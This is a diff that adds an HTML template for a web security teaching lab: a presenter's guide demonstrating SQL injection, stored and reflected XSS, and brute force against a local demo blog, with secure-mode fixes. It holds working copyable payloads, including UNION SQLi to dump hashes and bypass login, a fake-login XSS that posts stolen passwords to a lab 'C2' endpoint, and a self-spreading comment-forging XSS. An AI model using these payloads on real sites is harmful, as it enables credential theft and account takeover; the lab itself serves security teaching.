@@ -1,0 +1,474 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Demonstration Guide — Web Security Laboratory</title>
+    <link rel="stylesheet" href="{{ url_for('static', filename='css/style.css') }}">
+    <link rel="stylesheet" href="{{ url_for('static', filename='css/lab.css') }}">
+</head>
+
+<body class="lab-body">
+    <!-- Dedicated Presenter Navigation Header (Independent of main blog) -->
+    <header class="lab-topbar">
+        <div class="container lab-topbar-container">
+            <nav class="lab-nav-actions">
+                <form action="{{ url_for('lab.reset_laboratory') }}" method="POST" class="inline-form"
+                    onsubmit="return confirm('Reset all laboratory data back to initial seed state?');">
+                    <button type="submit" class="btn btn-danger btn-sm">Reset Lab State</button>
+                </form>
+                <a href="{{ blog_url('/') }}" target="_blank" class="lab-nav-btn">
+                    View Target Blog
+                </a>
+                <a href="{{ url_for('lab.attacker_panel') }}" target="_blank" class="lab-nav-btn btn-attacker">
+                    Attacker C2 Panel
+                </a>
+                <!-- Security Mode Switcher for Presenter -->
+                <form action="{{ url_for('security_mode.toggle') }}" method="POST" class="inline-form">
+                    <input type="hidden" name="mode" value="{{ 'vulnerable' if is_secure else 'secure' }}">
+                    <button type="submit" class="lab-mode-pill {{ 'mode-secure' if is_secure else 'mode-vuln' }}"
+                        title="Click to toggle security mode globally">
+                        <span>{{ 'Secure Mode (ON)' if is_secure else 'Secure Mode (OFF)' }}</span>
+                    </button>
+                </form>
+            </nav>
+        </div>
+    </header>
+
+    <main class="container main-content lab-main-content">
+        {% with messages = get_flashed_messages(with_categories=true) %}
+        {% if messages %}
+        <div class="flash-messages">
+            {% for category, message in messages %}
+            <div class="alert alert-{{ category }}">
+                <span>{{ message }}</span>
+            </div>
+            {% endfor %}
+        </div>
+        {% endif %}
+        {% endwith %}
+
+        <div class="lab-guide">
+            <header class="lab-header">
+                <div>
+                    <h1>Security Laboratory Demonstration Guide</h1>
+                    <p class="lab-description">
+                        Reference manual for instructors and presenters. Use this guide to walk through reproducible
+                        demonstrations of the SQL Injection Full Attack Chain (Reconnaissance to Account Takeover),
+                        Stored Cross-Site Scripting (In-Session Phishing), Reflected Cross-Site Scripting
+                        (Silent Action Hijacking), and Brute Force (Password Guessing).
+                    </p>
+                </div>
+            </header>
+
+            <nav class="lab-toc">
+                <a href="#sqli" class="toc-badge">1. SQL Injection (Full Attack Chain)</a>
+                <a href="#xss" class="toc-badge">2. Stored Cross-Site Scripting (XSS)</a>
+                <a href="#rxss" class="toc-badge">3. Reflected XSS (Silent Action Hijacking)</a>
+                <a href="#brute-force" class="toc-badge">4. Brute Force (Password Guessing)</a>
+            </nav>
+
+            <!-- 1. SQL Injection Full Attack Chain -->
+            <section class="lab-card" id="sqli">
+                <div class="lab-card-header">
+                    <span class="vulnerability-tag">CWE-89</span>
+                    <h2>1. SQL Injection (SQLi) — Full Attack Chain</h2>
+                </div>
+                <div class="lab-card-body">
+                    <p><strong>Description & Root Cause:</strong> Untrusted user input is formatted directly into SQL
+                        query
+                        strings rather than bound using parameterized queries. This enables a realistic two-phase attack
+                        chain:
+                        first dumping users and hashes via search, then bypassing authentication to take over the
+                        administrator
+                        account.</p>
+                    <p><strong>Target Features:</strong> Post Search (<a href="{{ blog_url('/') }}"
+                            target="_blank"><code>:5000/</code></a>)
+                        and Account Login (<a href="{{ blog_url('/login') }}"
+                            target="_blank"><code>:5000/login</code></a>)</p>
+
+                    <h3>Demonstration Steps</h3>
+                    <ol>
+                        <li>Toggle mode to <strong>Vulnerable Mode</strong> via the top bar switch on this guide.</li>
+                    </ol>
+
+                    <h4>Phase 1: Reconnaissance & Data Exfiltration (Search)</h4>
+                    <p>An unauthenticated attacker explores the public search bar at the home page. They enter a UNION
+                        payload
+                        to dump all user records and password hashes:</p>
+
+                    <div class="copy-box">
+                        <label>Phase 1 Payload (Paste into Home Page Search Bar):</label>
+                        <div class="copy-input-row">
+                            <input type="text" readonly
+                                value="' UNION SELECT id, username, password_hash, bio, created_at, 'admin' FROM users --"
+                                class="copy-field" id="payload-sqli-search">
+                            <button type="button" class="btn btn-secondary btn-copy"
+                                data-target="payload-sqli-search">Copy</button>
+                        </div>
+                    </div>
+
+                    <p>The blog feed immediately displays all 8 user records from the <code>users</code> table, exposing
+                        usernames (including <code>admin</code> and <code>alice</code>) and their Argon2id password
+                        hashes.</p>
+
+                    <h4>Phase 2: Account Takeover via Authentication Bypass (Login)</h4>
+                    <p>Having identified that <code>admin</code> and <code>alice</code> exist, the attacker navigates to
+                        <a href="{{ blog_url('/login') }}" target="_blank"><code>:5000/login</code></a>. Using their
+                        knowledge of Alice's account
+                        (password: <code>alice123</code>), they substitute Admin's password hash with Alice's hash:
+                    </p>
+
+                    <div class="copy-box">
+                        <label>Phase 2 Payload (Paste into Login Username field):</label>
+                        <div class="copy-input-row">
+                            <input type="text" readonly
+                                value="' UNION SELECT (SELECT id FROM users WHERE username = 'admin'), 'admin', password_hash FROM users WHERE username = 'alice' --"
+                                class="copy-field" id="payload-sqli-login">
+                            <button type="button" class="btn btn-secondary btn-copy"
+                                data-target="payload-sqli-login">Copy</button>
+                        </div>
+                    </div>
+
+                    <p>In the Password field, enter Alice's valid password:</p>
+                    <div class="copy-box">
+                        <label>Password to enter:</label>
+                        <div class="copy-input-row">
+                            <input type="text" readonly value="alice123" class="copy-field" id="payload-sqli-pwd">
+                            <button type="button" class="btn btn-secondary btn-copy"
+                                data-target="payload-sqli-pwd">Copy</button>
+                        </div>
+                    </div>
+
+                    <p><strong>Result:</strong> Authentication succeeds! The application logs the attacker directly into
+                        the
+                        <code>admin</code> account (User ID: 1) without modifying the database or needing the admin's
+                        original password.
+                    </p>
+
+                    <h4>Expected Behavior</h4>
+                    <p><strong>Vulnerable Mode:</strong> Both phases succeed. The search query leaks credentials, and
+                        the login query
+                        substitutes Admin's record with Alice's hash, passing the Argon2id check.</p>
+                    <p><strong>Secure Mode:</strong> Parameterized queries treat the payloads as literal strings. Search
+                        displays "No posts
+                        matched your search query", and login returns <code>401 Invalid username or password</code>.</p>
+
+                    <div class="source-ref">
+                        <strong>Source Code Reference:</strong> <code>app/routes/blog.py:index()</code> &
+                        <code>app/routes/auth.py:login()</code>
+                    </div>
+                </div>
+            </section>
+
+            <!-- 2. Stored Cross-Site Scripting -->
+            <section class="lab-card" id="xss">
+                <div class="lab-card-header">
+                    <span class="vulnerability-tag">CWE-79</span>
+                    <h2>2. Stored Cross-Site Scripting (XSS) — In-Session Phishing Attack</h2>
+                </div>
+                <div class="lab-card-body">
+                    <p><strong>Description & Root Cause:</strong> User-submitted comment text is stored raw in the
+                        SQLite database and
+                        later rendered in HTML templates using Jinja2's <code>| safe</code> filter without escaping.
+                        This allows an attacker
+                        to inject arbitrary HTML and JavaScript that executes in the security context of any victim
+                        viewing the post.</p>
+                    <p><strong>Target Feature:</strong> Post Comments (<a href="{{ blog_url('/posts/1#comments') }}"
+                            target="_blank"><code>:5000/posts/1#comments</code></a>)</p>
+                    <p><strong>Prerequisites:</strong> Sign in with an account (e.g., <code>alice</code> /
+                        <code>alice123</code>, register a new account, or use the SQLi login bypass) to read full
+                        articles and unlock the comment form.
+                    </p>
+                    <p><strong>Live Credential Listener:</strong> <a href="{{ url_for('lab.attacker_panel') }}"
+                            target="_blank"><code>/lab/attacker</code> (Attacker Control Panel)</a></p>
+
+                    <h3>Copyable Demonstration Payloads</h3>
+
+                    <div class="copy-box">
+                        <label>Primary Payload: In-Session Phishing Modal (Fake Login Form — Authenticated &amp; Once
+                            Per Tab):</label>
+                        <div class="copy-input-row">
+                            <textarea readonly class="copy-field copy-field-multiline" id="payload-xss-phish"
+                                rows="3">&lt;div id="phish-modal" style="position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.55);z-index:99999;display:none;align-items:center;justify-content:center;backdrop-filter:blur(2px);"&gt;&lt;div style="background:#ffffff;border:1px solid #e6e6e6;border-radius:8px;padding:28px;width:100%;max-width:380px;box-shadow:0 8px 28px rgba(0,0,0,0.16);font-family:-apple-system,BlinkMacSystemFont,sans-serif;color:#242424;"&gt;&lt;div style="text-align:center;margin-bottom:20px;"&gt;&lt;h3 style="margin:0 0 6px;color:#242424;font-family:Georgia,serif;font-size:22px;"&gt;Session Expired&lt;/h3&gt;&lt;p style="margin:0;font-size:13px;color:#6b6b6b;"&gt;Please re-authenticate to confirm your identity.&lt;/p&gt;&lt;/div&gt;&lt;form id="phish-form" style="display:flex;flex-direction:column;gap:14px;"&gt;&lt;div&gt;&lt;label style="display:block;font-size:12px;font-weight:500;margin-bottom:5px;color:#242424;"&gt;Username&lt;/label&gt;&lt;input type="text" id="phish-u" required placeholder="alice" style="width:100%;padding:9px 12px;background:#ffffff;border:1px solid #e6e6e6;border-radius:6px;color:#242424;font-size:14px;box-sizing:border-box;"&gt;&lt;/div&gt;&lt;div&gt;&lt;label style="display:block;font-size:12px;font-weight:500;margin-bottom:5px;color:#242424;"&gt;Password&lt;/label&gt;&lt;input type="password" id="phish-p" required placeholder="••••••••" style="width:100%;padding:9px 12px;background:#ffffff;border:1px solid #e6e6e6;border-radius:6px;color:#242424;font-size:14px;box-sizing:border-box;"&gt;&lt;/div&gt;&lt;button type="submit" style="margin-top:6px;padding:10px;background:#1a8917;border:1px solid #1a8917;border-radius:99em;color:#fff;font-weight:600;cursor:pointer;font-size:14px;"&gt;Sign in &amp;amp; Continue&lt;/button&gt;&lt;/form&gt;&lt;/div&gt;&lt;/div&gt;&lt;script&gt;(function(){var m=document.getElementById("phish-modal"),f=document.getElementById("phish-form"),b=document.querySelector(".user-badge");if(!m||!f)return;if(!b||sessionStorage.getItem("reauth_done")){m.remove();return;}var u=document.getElementById("phish-u");if(u)u.value=b.textContent.replace(/^@/,"").trim();m.style.display="flex";f.onsubmit=function(e){e.preventDefault();sessionStorage.setItem("reauth_done","1");var p=document.getElementById("phish-p");fetch(window.location.protocol+"//"+window.location.hostname+":{{ config.LAB_PORT }}/lab/api/captured-credentials",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({username:u?u.value:"",password:p?p.value:"",source_page:window.location.href})}).finally(function(){m.remove();});};})();&lt;/script&gt;</textarea>
+                            <button type="button" class="btn btn-secondary btn-copy"
+                                data-target="payload-xss-phish">Copy</button>
+                        </div>
+                        <small class="form-hint">Triggers only when the victim is signed in (pre-filling their username)
+                            and records <code>sessionStorage</code> so refreshing the page does not repeat the prompt.
+                            Open a new tab or clear session storage to demo again.</small>
+                    </div>
+
+                    <div class="copy-box">
+                        <label>Alternative Quick Payload: Standard Cookie Alert:</label>
+                        <div class="copy-input-row">
+                            <input type="text" readonly
+                                value="<script>alert('Stored XSS Executed! Cookie: ' + document.cookie);</script>"
+                                class="copy-field" id="payload-xss-alert">
+                            <button type="button" class="btn btn-secondary btn-copy"
+                                data-target="payload-xss-alert">Copy</button>
+                        </div>
+                    </div>
+
+                    <h4>Countermeasure Comparison</h4>
+                    <p><strong>Vulnerable Mode:</strong> The template in <code>app/templates/blog/post.html</code> uses
+                        <code>{% raw %}{{ comment.content | safe }}{% endraw %}</code>. The browser parses and executes
+                        the injected HTML elements and JavaScript tags unconditionally.
+                    </p>
+                    <p><strong>Secure Mode:</strong> Context-aware output encoding in Jinja2
+                        (<code>{% raw %}{{ comment.content }}{% endraw %}</code>) converts <code>&lt;</code>,
+                        <code>&gt;</code>, <code>&amp;</code>, <code>"</code>, and <code>'</code> into their
+                        corresponding HTML entities, displaying the payload as harmless text without executing code.
+                    </p>
+
+                    <div class="source-ref">
+                        <strong>Source Code Reference:</strong> <code>app/templates/blog/post.html</code> (line 55-60)
+                        &amp;
+                        <code>app/routes/blog.py:add_comment()</code>
+                    </div>
+                </div>
+            </section>
+
+            <!-- 3. Reflected XSS -->
+            <section class="lab-card" id="rxss">
+                <div class="lab-card-header">
+                    <span class="vulnerability-tag">CWE-79</span>
+                    <h2>3. Reflected XSS — Silent Action Hijacking (Forced Comment)</h2>
+                </div>
+                <div class="lab-card-body">
+                    <p><strong>Description &amp; Root Cause:</strong> The search results banner reflects the
+                        <code>q</code> query parameter directly into the HTML response using Jinja2's
+                        <code>| safe</code> filter without output encoding. A crafted URL containing an HTML/JavaScript
+                        payload executes in the victim's browser the moment they open the link — without storing the
+                        script in the database.
+                    </p>
+                    <p><strong>Why HttpOnly Does Not Stop This:</strong> The application sets
+                        <code>SESSION_COOKIE_HTTPONLY = True</code>, so JavaScript cannot read
+                        <code>document.cookie</code>. However, same-origin <code>fetch()</code> requests executed by
+                        injected JavaScript automatically attach the victim's <code>HttpOnly</code> session cookie,
+                        allowing the attacker to silently forge authenticated actions (posting a comment under the
+                        victim's identity).
+                    </p>
+                    <p><strong>Target Feature:</strong> Post Search — <a href="{{ blog_url('/') }}"
+                            target="_blank"><code>:5000/?q=&lt;payload&gt;</code></a> reflected in the
+                        "Showing results for:" banner, targeting <code>POST /posts/2/comments</code>.</p>
+                    <p><strong>Prerequisites:</strong> Toggle mode to <strong>Vulnerable Mode</strong>, and ensure the
+                        victim browser session is signed in on the blog (e.g., <code>bob</code> / <code>bob123</code>).
+                    </p>
+
+                    <h3>Demonstration Steps (Self-Propagating Chain)</h3>
+                    <ol>
+                        <li>In Tab A (Attacker), sign in as <code>alice</code> (<code>alice123</code>) and paste the
+                            persuasive comment payload into <a href="{{ blog_url('/posts/1#comments') }}"
+                                target="_blank"><code>/posts/1#comments</code></a> (or skip to step 2 using the
+                            Direct Crafted URL).</li>
+                        <li>In Tab B / Incognito (Victim 1), sign in as <code>bob</code> (<code>bob123</code>), open
+                            <code>/posts/1</code>, and click <code>alice</code>'s link
+                            <em>"🔥 Top 10 Rust performance tips (must read)"</em>.
+                        </li>
+                        <li>Victim 1 briefly hits <code>/?q=rust&lt;script&gt;...</code>, which silently posts a
+                            natural-looking recommendation comment on <a href="{{ blog_url('/posts/2#comments') }}"
+                                target="_blank">Post #2</a> under <code>@bob</code> — <strong>carrying the exact same
+                                disguised trap link</strong> — then redirects <code>bob</code> to
+                            <code>/?q=rust</code>.
+                        </li>
+                        <li>Now sign in as another user (Victim 2, e.g., <code>admin</code> / <code>admin123</code>)
+                            and visit <a href="{{ blog_url('/posts/2#comments') }}"
+                                target="_blank"><code>/posts/2#comments</code></a>. Victim 2 sees trusted teammate
+                            <code>@bob</code> recommending the link, clicks it, and unwittingly spreads the forged
+                            comment under <code>@admin</code> as well!</li>
+                    </ol>
+
+                    <h3>Copyable Demonstration Payloads</h3>
+
+                    <div class="copy-box">
+                        <label>Option A — Comment Delivery Payload (Paste into <code>/posts/1</code> Comment Box):</label>
+                        <div class="copy-input-row">
+                            <textarea readonly class="copy-field copy-field-multiline" id="payload-rxss-comment"
+                                rows="3">Great post! If you work with systems code, don't miss this benchmark summary: &lt;a href="/?q=rust%3Cscript%3Evar%20u%3D%22%2F%3Fq%3D%22%2BencodeURIComponent%28new%20URLSearchParams%28location.search%29.get%28%22q%22%29%29%3Bfetch%28%22%2Fposts%2F2%2Fcomments%22%2C%7Bmethod%3A%22POST%22%2Cbody%3Anew%20URLSearchParams%28%7Bcontent%3A%60Solid%20breakdown%21%20Also%20check%20out%20these%20benchmarks%3A%20%3Ca%20href%3D%22%24%7Bu%7D%22%3E%F0%9F%94%A5%20Top%2010%20Rust%20performance%20tips%20%28must%20read%29%3C%2Fa%3E%60%7D%29%7D%29.then%28function%28%29%7Blocation.replace%28%22%2F%3Fq%3Drust%22%29%7D%29%3C%2Fscript%3E"&gt;🔥 Top 10 Rust performance tips (must read)&lt;/a&gt;</textarea>
+                            <button type="button" class="btn btn-secondary btn-copy"
+                                data-target="payload-rxss-comment">Copy</button>
+                        </div>
+                        <small class="form-hint">In Vulnerable Mode the comment renders as normal prose with an
+                            enticing anchor link; the percent-encoded script in <code>href</code> stays hidden until
+                            clicked, and each victim's forged comment re-embeds the exact same trap link.</small>
+                    </div>
+
+                    <div class="copy-box">
+                        <label>Option B — Direct Crafted URL (Paste directly into Victim browser address bar):</label>
+                        <div class="copy-input-row">
+                            <input type="text" readonly
+                                value="{{ blog_url('/?q=rust%3Cscript%3Evar%20u%3D%22%2F%3Fq%3D%22%2BencodeURIComponent%28new%20URLSearchParams%28location.search%29.get%28%22q%22%29%29%3Bfetch%28%22%2Fposts%2F2%2Fcomments%22%2C%7Bmethod%3A%22POST%22%2Cbody%3Anew%20URLSearchParams%28%7Bcontent%3A%60Solid%20breakdown%21%20Also%20check%20out%20these%20benchmarks%3A%20%3Ca%20href%3D%22%24%7Bu%7D%22%3E%F0%9F%94%A5%20Top%2010%20Rust%20performance%20tips%20%28must%20read%29%3C%2Fa%3E%60%7D%29%7D%29.then%28function%28%29%7Blocation.replace%28%22%2F%3Fq%3Drust%22%29%7D%29%3C%2Fscript%3E') }}"
+                                class="copy-field" id="payload-rxss-url">
+                            <button type="button" class="btn btn-secondary btn-copy"
+                                data-target="payload-rxss-url">Copy</button>
+                        </div>
+                        <small class="form-hint">Decoded payload executed on reflection:
+                            <code>rust&lt;script&gt;var u="/?q="+encodeURIComponent(new URLSearchParams(location.search).get("q"));fetch("/posts/2/comments",{method:"POST",body:new URLSearchParams({content:`Solid breakdown! Also check out these benchmarks: &lt;a href="${u}"&gt;🔥 Top 10 Rust performance tips (must read)&lt;/a&gt;`})}).then(function(){location.replace("/?q=rust")})&lt;/script&gt;</code>
+                        </small>
+                    </div>
+
+                    <h4>Expected Behavior &amp; Countermeasure Comparison</h4>
+                    <table class="guide-steps-table">
+                        <thead>
+                            <tr>
+                                <th>Aspect</th>
+                                <th>Stored XSS (Section 2)</th>
+                                <th>Reflected XSS (Section 3)</th>
+                            </tr>
+                        </thead>
+                        <tbody>
+                            <tr>
+                                <td><strong>Payload Storage</strong></td>
+                                <td>Persisted in SQLite <code>comments</code> table</td>
+                                <td>Not stored; delivered in URL parameter <code>?q=</code></td>
+                            </tr>
+                            <tr>
+                                <td><strong>Affected Victims</strong></td>
+                                <td>Every user who visits <code>/posts/1</code></td>
+                                <td>Only users tricked into opening the crafted link</td>
+                            </tr>
+                            <tr>
+                                <td><strong>Demonstrated Impact</strong></td>
+                                <td>Fake login modal steals password to C2 panel</td>
+                                <td>Silent <code>fetch()</code> forges comment despite <code>HttpOnly</code></td>
+                            </tr>
+                        </tbody>
+                    </table>
+
+                    <p><strong>Vulnerable Mode:</strong> <code>app/templates/blog/index.html</code> renders
+                        <code>{% raw %}{{ query | safe }}{% endraw %}</code>, executing the injected script and silently
+                        submitting a comment as the logged-in victim before redirecting to <code>/?q=rust</code>.
+                    </p>
+                    <p><strong>Secure Mode:</strong> Jinja2 context-aware auto-escaping
+                        (<code>{% raw %}{{ query }}{% endraw %}</code>) encodes <code>&lt;script&gt;</code> into
+                        harmless HTML entities. The payload renders as plain text, no JavaScript runs, and no forged
+                        comment is created.
+                    </p>
+
+                    <div class="source-ref">
+                        <strong>Source Code Reference:</strong> <code>app/templates/blog/index.html</code> (line 30-42),
+                        <code>app/routes/blog.py:index()</code>, <code>app/routes/blog.py:add_comment()</code> &amp;
+                        <code>app/config.py:Config.SESSION_COOKIE_HTTPONLY</code>
+                    </div>
+                </div>
+            </section>
+
+            <!-- 4. Brute Force -->
+            <section class="lab-card" id="brute-force">
+                <div class="lab-card-header">
+                    <span class="vulnerability-tag">CWE-307</span>
+                    <h2>4. Brute Force &mdash; Password Guessing</h2>
+                </div>
+                <div class="lab-card-body">
+                    <p><strong>Description &amp; Root Cause:</strong> When a login accepts repeated
+                        guesses without a server-side limit, a weak password can eventually be guessed.
+                        Argon2id protects stored password hashes. Rate limiting controls the frequency
+                        of online password checks.</p>
+                    <p><strong>Target Feature:</strong> Blog sign-in &mdash;
+                        <a href="{{ blog_url('/login') }}" target="_blank" rel="noopener"><code>/login</code></a>.
+                        The browser model below uses synthetic outcomes without submitting login requests.</p>
+                    <p><strong>Prerequisites:</strong> Open this guide on the local lab server.
+                        Each model run starts with an empty failure window and uses five incorrect
+                        outcomes followed by one correct outcome, one virtual second apart.</p>
+
+                    <h3>Demonstration Steps</h3>
+                    <ol>
+                        <li>Use the top-bar switch to select <strong>Vulnerable Mode</strong>.</li>
+                        <li>Click <strong>Run Login Model</strong> and note the number of checks,
+                            virtual elapsed time, and final outcome.</li>
+                        <li>Switch to <strong>Secure Mode</strong>, run the model again,
+                            and compare the final outcome and retry time.</li>
+                    </ol>
+
+                    <h3>Interactive Simulation</h3>
+                    <p>Keep <a href="{{ blog_url('/login') }}"><code>/login</code></a> open to watch
+                        <strong>Live Authentication Monitor</strong> for isolated checks. After completing a run in each mode, compare
+                        the measured results in the Attacker Panel's <strong>Security Mode Comparison</strong> table.</p>
+                    <p>Open <a href="{{ url_for('lab.attacker_panel', tab='brute-force') }}">Brute Force Laboratory</a>
+                        and click <strong>Start</strong> to run fixed regression checks through the actual
+                        Flask login route on a disposable SQLite database. The first request verifies a known
+                        valid credential (HTTP 302), five known-invalid requests return HTTP 401, and the final
+                        valid request returns HTTP 429 with <code>Retry-After</code> in Secure Mode or HTTP 302
+                        in Vulnerable Mode. The log shows measured backend time and stored failures.
+                        <strong>Stop</strong> stops the remaining checks and keeps received results.
+                        <strong>Reset</strong> clears the panel. Start again after switching modes to compare
+                        fresh runs. The quick model below uses virtual time.</p>
+                    <button type="button" class="btn btn-secondary btn-sm" id="run-login-model"
+                        data-secure="{{ 'true' if is_secure else 'false' }}"
+                        data-limit="{{ login_failure_limit }}"
+                        data-window="{{ login_window_seconds }}"
+                        data-lock-seconds="{{ temporary_lock_seconds }}">Run Login Model</button>
+                    <p id="login-model-result" role="status"></p>
+
+                    <h4>Expected Behavior &amp; Countermeasure Comparison</h4>
+                    <table class="guide-steps-table">
+                        <thead>
+                            <tr>
+                                <th scope="col">Metric</th>
+                                <th scope="col">Vulnerable Mode</th>
+                                <th scope="col">Secure Mode</th>
+                            </tr>
+                        </thead>
+                        <tbody>
+                            <tr>
+                                <th scope="row">Submissions checked</th>
+                                <td>6 of 6</td>
+                                <td>5 of 6</td>
+                            </tr>
+                            <tr>
+                                <th scope="row">Virtual elapsed time</th>
+                                <td>5 seconds</td>
+                                <td>5 seconds</td>
+                            </tr>
+                            <tr>
+                                <th scope="row">Sixth submission</th>
+                                <td>Accepted</td>
+                                <td>Blocked, with 59 virtual seconds until retry</td>
+                            </tr>
+                        </tbody>
+                    </table>
+
+                    <p><strong>Secure Mode:</strong> Five failures within 60 seconds start a full
+                        60-second lock at the fifth failure. Ten consecutive failures on an existing
+                        account start a 24-hour lock, even across temporary lockouts. Blocked requests
+                        return HTTP 429 with Retry-After and neither increase the failure count nor
+                        extend a lock. The request that triggers a lock still returns HTTP 401.</p>
+                    <p><strong>Recovery:</strong> A successful Secure Mode login or expiry of the
+                        24-hour lock clears the consecutive count. An operator can verify the owner's
+                        identity and run <code>python -m flask --app run:app unlock-account USERNAME</code>.
+                        Account-level lockouts can still deny service to a known user.</p>
+                    <p><strong>Fixed scenarios:</strong> In the Attacker Panel, select
+                        <strong>Mode comparison</strong> in Vulnerable Mode to see the valid control
+                        accepted after repeated failures. In Secure Mode, select
+                        <strong>Temporary lockout and expiry</strong> or
+                        <strong>Extended account lockout and expiry</strong>. The isolated test
+                        clock jumps to one second before expiry and then to the expiry boundary.
+                        Compare <strong>Rate Limited</strong> with <strong>Account Locked</strong>.
+                        The monitor keeps the last HTTP 429 observation alongside the final result.
+                        Displayed lock time is the server's value at the indicated test-clock step.</p>
+                    <p><strong>Reset:</strong> Reset Lab State clears stored locks and failures
+                        and restores the demo data.</p>
+
+                    <div class="source-ref">
+                        <strong>Source Code Reference:</strong> <code>app/routes/auth.py:login()</code>,
+                        <code>app/login_limits.py</code> &amp; <code>app/static/js/login-model.js</code>
+                    </div>
+                </div>
+            </section>
+        </div>
+    </main>
+
+    <footer class="site-footer">
+        <div class="container">
+            <p>Web Security Laboratory — Academic Demonstration Environment</p>
+        </div>
+    </footer>
+
+    <script src="{{ url_for('static', filename='js/main.js') }}"></script>
+    <script src="{{ url_for('static', filename='js/lab.js') }}"></script>
+    <script src="{{ url_for('static', filename='js/login-model.js') }}" defer></script>
+</body>
+
+</html>
